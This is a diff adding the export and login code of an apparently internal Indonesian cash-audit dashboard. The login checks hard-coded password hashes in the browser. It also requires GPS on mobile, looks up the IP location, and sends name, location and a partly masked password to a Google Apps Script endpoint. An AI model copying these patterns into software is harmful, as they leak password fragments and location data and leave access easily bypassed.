+  if(typeof ExcelJS==='undefined'){flash('Library Excel belum termuat, coba lagi sebentar.');return}
+  const keys=keysFor(ACTIVE),keep=STT;let n=0;
+  try{
+    for(const k of keys){
+      const d=STATE.data[k];if(!d||!d.rep)continue;
+      const b=CFG.branches.find(x=>x.key===k),wb=new ExcelJS.Workbook();wb.creator='Internal Audit';
+      await exportBranch(k,{wb});
+      for(const t of ['kecil','kasir']){STT=t;await exportStXlsx({wb,keys:[k]})}
+      await exportSelisih([k],null,null,{wb});
+      await saveFile(await wb.xlsx.writeBuffer(),'Hasil Cash Opname Lengkap '+b.label+' '+fileStamp(d.ba.title)+'.xlsx');n++;
+    }
+    flash(n?'File Excel semua tab disiapkan.':'Data belum siap.');
+  }catch(e){flash((e&&e.code)==='declined'?'Penyimpanan dibatalkan.':'Export gagal: '+((e&&e.message)||e))}
+  finally{STT=keep}
+}
+async function exportAllPdf(){
+  if(ROLE!=='master')return;
+  if(!pdfOk()){flash('Library PDF belum termuat, coba lagi sebentar.');return}
+  const keys=keysFor(ACTIVE),keep=STT;
+  try{
+    const b=CFG.branches.find(x=>x.key===ACTIVE),lab=b?b.label:'Semua Bengkel',doc=pdfNew();let first=true,stamp=pdfStamp();
+    keys.forEach(k=>{
+      const d=STATE.data[k];if(!d||!d.rep)return;
+      d.label=CFG.branches.find(x=>x.key===k).label;
+      pdfBA(doc,d,first);first=false;
+      ['kecil','kasir'].forEach(t=>{STT=t;pdfST(doc,d,k,false)});
+      if(keys.length===1)stamp=fileStamp(d.ba.title);
+    });
+    if(first){flash('Data belum siap.');return}
+    pdfSelisih(doc,collectSelisih(keys),'LAPORAN SELISIH CASH OPNAME','Data yang masih belum sesuai antara sheet Ket dan Berita Acara — '+lab,false);
+    await pdfSave(doc,'Hasil Cash Opname Lengkap '+lab+' '+stamp+'.pdf');
+    flash('File PDF semua tab disiapkan.');
+  }catch(e){flash((e&&e.code)==='declined'?'Penyimpanan dibatalkan.':'Export PDF gagal: '+((e&&e.message)||e))}
+  finally{STT=keep}
+}
+function xmClose(){document.querySelectorAll('.xmenu').forEach(m=>{m.hidden=true})}
+function xmOpen(btn,isX){
+  const m=btn.parentNode.querySelector('.xmenu'),was=!m.hidden;xmClose();if(was)return;
+  const nm={ba:'Berita Acara',st:'Serah Terima '+(STT==='kecil'?'Kas Kecil':'Kasir'),pph:'PPh 23',sel:'Laporan Selisih'}[SUB]||'';
+  m.innerHTML='<button type="button" data-m="one"><b>Tab ini</b><small>'+nm+'</small></button><button type="button" data-m="all"><b>Semua tab</b><small>Berita Acara, Serah Terima Kas Kecil &amp; Kasir, PPh 23, Selisih</small></button>';
+  m.querySelector('[data-m=one]').onclick=()=>{xmClose();isX?exportXlsx():exportPdf()};
+  m.querySelector('[data-m=all]').onclick=()=>{xmClose();isX?exportAllXlsx():exportAllPdf()};
+  m.hidden=false;
+}
+document.addEventListener('click',e=>{if(!e.target.closest('.xm'))xmClose()});
+document.addEventListener('keydown',e=>{if(e.key==='Escape')xmClose()});
+/* ===================== EVENT ===================== */
+$('#bReload').onclick=loadAll;
+$('#bXls').onclick=e=>{e.stopPropagation();xmOpen(e.currentTarget,true)};
+document.querySelectorAll('#seg .sg').forEach(b=>b.onclick=()=>{SUB=b.dataset.s;render()});
+$('#bPrint').onclick=e=>{e.stopPropagation();xmOpen(e.currentTarget,false)};
+
+/* ===================== LOGIN ===================== */
+const AUTH={master:'935ac1b85b577f33a2935a37d4eef91e1f963d5fdf27ef950eccd379c75ec440',viewer:'67d0ab70e0b614c4a4945c3af6c66e57bf2f22f741536ad3a1d87b1a326e5e2a'};
+let ROLE=null,USER='',STARTED=false;
+function sha256(s){
+  const K=[0x428a2f98,0x71374491,0xb5c0fbcf,0xe9b5dba5,0x3956c25b,0x59f111f1,0x923f82a4,0xab1c5ed5,0xd807aa98,0x12835b01,0x243185be,0x550c7dc3,0x72be5d74,0x80deb1fe,0x9bdc06a7,0xc19bf174,0xe49b69c1,0xefbe4786,0x0fc19dc6,0x240ca1cc,0x2de92c6f,0x4a7484aa,0x5cb0a9dc,0x76f988da,0x983e5152,0xa831c66d,0xb00327c8,0xbf597fc7,0xc6e00bf3,0xd5a79147,0x06ca6351,0x14292967,0x27b70a85,0x2e1b2138,0x4d2c6dfc,0x53380d13,0x650a7354,0x766a0abb,0x81c2c92e,0x92722c85,0xa2bfe8a1,0xa81a664b,0xc24b8b70,0xc76c51a3,0xd192e819,0xd6990624,0xf40e3585,0x106aa070,0x19a4c116,0x1e376c08,0x2748774c,0x34b0bcb5,0x391c0cb3,0x4ed8aa4a,0x5b9cca4f,0x682e6ff3,0x748f82ee,0x78a5636f,0x84c87814,0x8cc70208,0x90befffa,0xa4506ceb,0xbef9a3f7,0xc67178f2];
+  const b=Array.from(new TextEncoder().encode(s)),l=b.length*8;b.push(0x80);while(b.length%64!==56)b.push(0);
+  for(let i=7;i>=0;i--)b.push(i>3?0:(l>>>(i*8))&255);
+  let h=[0x6a09e667,0xbb67ae85,0x3c6ef372,0xa54ff53a,0x510e527f,0x9b05688c,0x1f83d9ab,0x5be0cd19];
+  const R=(x,n)=>(x>>>n)|(x<<(32-n));
+  for(let o=0;o<b.length;o+=64){
+    const w=new Array(64);for(let i=0;i<16;i++)w[i]=(b[o+i*4]<<24)|(b[o+i*4+1]<<16)|(b[o+i*4+2]<<8)|b[o+i*4+3];
+    for(let i=16;i<64;i++){const s0=R(w[i-15],7)^R(w[i-15],18)^(w[i-15]>>>3),s1=R(w[i-2],17)^R(w[i-2],19)^(w[i-2]>>>10);w[i]=(w[i-16]+s0+w[i-7]+s1)|0}
+    let [a,c,d,e,f,g,hh,j]=h;
+    for(let i=0;i<64;i++){const S1=R(f,6)^R(f,11)^R(f,25),ch=(f&g)^(~f&hh),t1=(j+S1+ch+K[i]+w[i])|0,S0=R(a,2)^R(a,13)^R(a,22),mj=(a&c)^(a&d)^(c&d),t2=(S0+mj)|0;j=hh;hh=g;g=f;f=(e+t1)|0;e=d;d=c;c=a;a=(t1+t2)|0}
+    h=[(h[0]+a)|0,(h[1]+c)|0,(h[2]+d)|0,(h[3]+e)|0,(h[4]+f)|0,(h[5]+g)|0,(h[6]+hh)|0,(h[7]+j)|0];
+  }
+  return h.map(x=>(x>>>0).toString(16).padStart(8,'0')).join('');
+}
+function startApp(){
+  if(STARTED)return;STARTED=true;
+  initMcp().then(loadAll);
+  TIMER=setInterval(()=>{if(!document.hidden)loadAll()},CFG.refreshMs);
+}
+function enter(role,name){
+  ROLE=role;USER=name;
+  document.body.classList.remove('locked');document.body.classList.toggle('viewer',role==='viewer');
+  startApp();
+}
+/* ---- nama wajib isi + persetujuan perangkat + notifikasi email ---- */
+const APPS_SCRIPT_URL='https://script.google.com/macros/s/AKfycbyLl7p16a1CSTj2prCGzKjUDxeIEyJsWwaCG_Nu2EEIFV2eoDlB7onRJ0KvMyPnNaAljw/exec';
+const CABANG_NAME='Cash Opname Bengkel';
+const NAMA_KATA_TERLARANG=["cash","opname","bengkel","adam","malik","flamboyan","body","repair","otoxpert","admin","dashboard","perintis","perkasa","test","tes","nama"];
+function validName(v){
+  v=(v||'').trim();
+  if(!/^[A-Za-z.' -]+$/.test(v))return false;
+  const words=v.split(/\s+/).filter(Boolean);
+  if(words.length<2)return false;
+  const lower=v.toLowerCase();
+  for(let i=0;i<NAMA_KATA_TERLARANG.length;i++){ if(lower.indexOf(NAMA_KATA_TERLARANG[i])>=0)return false; }
+  return true;
+}
+function _ambilPerangkat(){var ua=navigator.userAgent||'';var os='Tidak diketahui';if(/Windows/i.test(ua))os='Windows';else if(/Android/i.test(ua))os='Android';else if(/iPhone|iPad|iPod/i.test(ua))os='iOS';else if(/Macintosh|Mac OS/i.test(ua))os='Mac';else if(/Linux/i.test(ua))os='Linux';var br='Tidak diketahui';if(/Edg\//i.test(ua))br='Edge';else if(/OPR\//i.test(ua))br='Opera';else if(/Chrome\//i.test(ua)&&!/Chromium/i.test(ua))br='Chrome';else if(/Firefox\//i.test(ua))br='Firefox';else if(/Safari\//i.test(ua)&&!/Chrome/i.test(ua))br='Safari';return{os:os,br:br};}
+function _samarkanPassword(pw){pw=String(pw||'');var n=pw.length;if(!n)return '';if(n<=4)return pw[0]+'*'.repeat(n-1);return pw.slice(0,2)+'*'.repeat(n-4)+pw.slice(-2);}
+function _ambilGeoIP(){return new Promise(function(resolve){var done=false;var timer=setTimeout(function(){if(!done){done=true;resolve({});}},2500);fetch('https://ipapi.co/json/').then(function(r){return r.json();}).then(function(d){if(done)return;done=true;clearTimeout(timer);resolve({ip:d.ip||'-',negara:d.country_name||'-',kota:d.city||'-',lat:(d.latitude!=null?d.latitude:''),lng:(d.longitude!=null?d.longitude:'')});}).catch(function(){if(!done){done=true;clearTimeout(timer);resolve({});}});});}
+function _mintaLokasiGPS(){return new Promise(function(resolve,reject){if(!navigator.geolocation){reject('nogeo');return;}navigator.geolocation.getCurrentPosition(function(pos){resolve({lat:pos.coords.latitude,lng:pos.coords.longitude});},function(err){reject(err);},{enableHighAccuracy:true,timeout:10000,maximumAge:60000});});}
+function _isMobileDevice(){return /Android|iPhone|iPad|iPod|Mobile|Windows Phone|BlackBerry|webOS/i.test(navigator.userAgent||'');}
+function _alamatDariKoordinat(lat,lng){return fetch('https://nominatim.openstreetmap.org/reverse?format=json&lat='+lat+'&lon='+lng+'&zoom=18&addressdetails=1',{headers:{'Accept':'application/json'}}).then(function(r){return r.json();}).then(function(d){var a=d.address||{};return{alamat:d.display_name||'-',negara:a.country||'-',kota:a.city||a.town||a.village||a.county||a.regency||'-'};}).catch(function(){return{alamat:'-',negara:'-',kota:'-'};});}
+function _getDeviceId(){try{var id=localStorage.getItem('pp_device_id');if(!id||id==='undefined'||id==='null'){id=Date.now().toString(36)+'-'+Math.random().toString(36).slice(2)+'-'+Math.random().toString(36).slice(2);localStorage.setItem('pp_device_id',id);}return id;}catch(e){return 'no-storage-'+Date.now()+'-'+Math.random().toString(36).slice(2);}}
+function _cekPerangkatSekali(nama,cabang,urlScript){return new Promise(function(resolve){var id=_getDeviceId();var cbName='_devcb_'+Date.now()+'_'+Math.floor(Math.random()*1e6);var done=false;var script=document.createElement('script');var timer=setTimeout(function(){if(!done){done=true;cleanup();resolve(null);}},9000);function cleanup(){clearTimeout(timer);try{delete window[cbName];}catch(e){window[cbName]=undefined;}if(script.parentNode)script.parentNode.removeChild(script);}window[cbName]=function(data){if(done)return;done=true;cleanup();resolve(data||null);};script.src=urlScript+'?action=cek&device='+encodeURIComponent(id)+'&nama='+encodeURIComponent(nama)+'&cabang='+encodeURIComponent(cabang)+'&callback='+cbName;script.onerror=function(){if(!done){done=true;cleanup();resolve(null);}};document.body.appendChild(script);});}
+function _cekPerangkat(nama,cabang,urlScript){return _cekPerangkatSekali(nama,cabang,urlScript).then(function(r){if(r)return r;return _cekPerangkatSekali(nama,cabang,urlScript);}).then(function(r){if(r)return r;return _cekPerangkatSekali(nama,cabang,urlScript);}).then(function(r){return r||{status:'error'};});}
+function sendLoginNotif(nama,cabang,akses,pwTyped,loc){
+  var _dev=_ambilPerangkat();
+  _ambilGeoIP().then(function(geo){
+    if(loc){geo.lat=loc.lat;geo.lng=loc.lng;if(loc.negara)geo.negara=loc.negara;if(loc.kota)geo.kota=loc.kota;}
+    try{
+      fetch(APPS_SCRIPT_URL,{method:'POST',mode:'no-cors',headers:{'Content-Type':'text/plain;charset=utf-8'},body:JSON.stringify({nama:nama,status:'Berhasil',password:_samarkanPassword(pwTyped),cabang:cabang,link:location.href,akses:akses,perangkat:_dev.os,browser:_dev.br,ip:geo.ip||'-',negara:geo.negara||'-',kota:geo.kota||'-',lat:geo.lat||'',lng:geo.lng||'',alamat:(loc&&loc.alamat)||'-',waktu:new Date().toISOString()})});
+    }catch(e){}
+  });
+}
+$('#lgEye').onclick=()=>{const p=$('#lgPass');p.type=p.type==='password'?'text':'password'};
+$('#lgForm').onsubmit=async e=>{
+  e.preventDefault();
+  const name=$('#lgUser').value.trim(),pwTyped=$('#lgPass').value;
+  const btn=$('#lgForm').querySelector('.lg-btn');
+  if(!name){$('#lgErr').textContent='Nama wajib diisi.';$('#lgUser').focus();return}
+  if(!validName(name)){$('#lgErr').textContent='Masukkan nama lengkap yang benar (minimal 2 kata).';$('#lgUser').focus();return}
+  const h=sha256('cashopname:'+pwTyped);
+  const role=h===AUTH.master?'master':h===AUTH.viewer?'viewer':null;
+  if(!role){$('#lgErr').textContent='Kata sandi salah.';$('#lgPass').select();return}
+  btn.disabled=true;$('#lgErr').textContent='Memeriksa perangkat...';
+  const chk=await _cekPerangkat(name,CABANG_NAME,APPS_SCRIPT_URL);
+  if(chk.status!=='approved'){
+    $('#lgErr').textContent=chk.status==='pending'?'Perangkat ini belum disetujui admin. Permintaan sudah dikirim, coba Masuk lagi setelah disetujui.':(chk.status==='rejected'?'Perangkat ini ditolak admin.':'Tidak bisa menghubungi server. Coba lagi.');
+    btn.disabled=false;return;
+  }
+  let loc=null;
+  if(_isMobileDevice()){
+    $('#lgErr').textContent='Meminta izin lokasi...';
+    try{
+      const gps=await _mintaLokasiGPS();
+      const geo=await _alamatDariKoordinat(gps.lat,gps.lng);
+      loc={lat:gps.lat,lng:gps.lng,alamat:geo.alamat,negara:geo.negara,kota:geo.kota};
+    }catch(gpsErr){
+      $('#lgErr').textContent='Izin lokasi diperlukan untuk login. Mohon izinkan akses lokasi, lalu coba lagi.';
+      btn.disabled=false;return;
+    }
+  }
+  sendLoginNotif(name,CABANG_NAME,role==='master'?'Bisa Edit (master)':'Hanya Lihat (viewer)',pwTyped,loc);
+  btn.disabled=false;$('#lgErr').textContent='';
+  enter(role,name||'Pengguna');
+};
+document.addEventListener('visibilitychange',()=>{if(!document.hidden&&STATE.loadedAt&&Date.now()-STATE.loadedAt.getTime()>CFG.refreshMs)loadAll()});
+window.addEventListener('focus',()=>{if(STATE.loadedAt&&Date.now()-STATE.loadedAt.getTime()>CFG.refreshMs)loadAll()});
+</script>
+</body>
+</html>
